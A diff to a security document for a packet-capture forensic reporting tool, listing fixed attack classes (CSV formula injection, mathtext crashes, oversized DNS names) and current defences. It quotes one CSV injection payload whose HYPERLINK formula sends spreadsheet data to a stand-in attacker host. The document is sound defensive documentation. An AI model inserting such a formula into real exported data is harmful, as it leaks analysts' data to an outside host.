@@ -16,10 +16,15 @@ Concrete attacks in this class that have already been found and fixed (see `git 
 | --- | --- |
 | CSV formula injection (CWE-1236) | A threat-intel provider tag such as `=HYPERLINK("https://evil.tld/?d="&A1,"Open")` executed when the analyst opened the CSV in Excel |
 | matplotlib mathtext | A hostname containing `$$` raised `ValueError` during chart rendering, so **no report was produced at all** — an attacker could suppress the forensic artifact for their own traffic |
+| Oversized DNS names | Ten ~250-character names made one PDF table row taller than a page; ReportLab raised `LayoutError` and **no PDF was produced** |
 
-Both are covered by regression tests, including one that builds a real hostile capture and runs the whole pipeline over it (`tests/test_main.py::test_hostile_capture_produces_all_outputs_without_active_payloads`).
+All are covered by regression tests, including one that builds a real hostile capture and runs the whole pipeline over it (`tests/test_main.py::test_hostile_capture_produces_all_outputs_without_active_payloads`).
 
-Defences currently in place: Jinja2 autoescaping for the HTML report, `xml.sax.saxutils.escape` on every PDF paragraph built from capture data, formula neutralisation at the single CSV write choke point, mathtext parsing disabled globally, no `eval`/`exec`/`pickle`/`shell=True` anywhere, and a non-root container user.
+Defences currently in place: Jinja2 autoescaping for the HTML report, `xml.sax.saxutils.escape` on every PDF paragraph built from capture data, formula neutralisation at the single CSV write choke point, mathtext parsing disabled globally, PDF rows that can split across pages, HTTP redirects refused so API keys cannot be forwarded to another host, no `eval`/`exec`/`pickle`/`shell=True` anywhere, and a non-root container user.
+
+## Privacy of the investigation
+
+With API keys configured, every public IP in the capture is sent to VirusTotal, AbuseIPDB and OTX. That can reveal an ongoing investigation. Use `--no-intel` to keep the analysis entirely local.
 
 ## Reporting a vulnerability
 
